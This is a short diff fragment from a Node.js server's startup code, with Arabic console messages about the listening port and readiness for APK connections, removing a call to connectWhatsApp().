     console.log('🔗 السيرفر شغال على PORT:', port);
     console.log('📱 جاهز لاستقبال اتصالات APK');
     console.log('🚀 =================================');
-    
-    connectWhatsApp();
 });
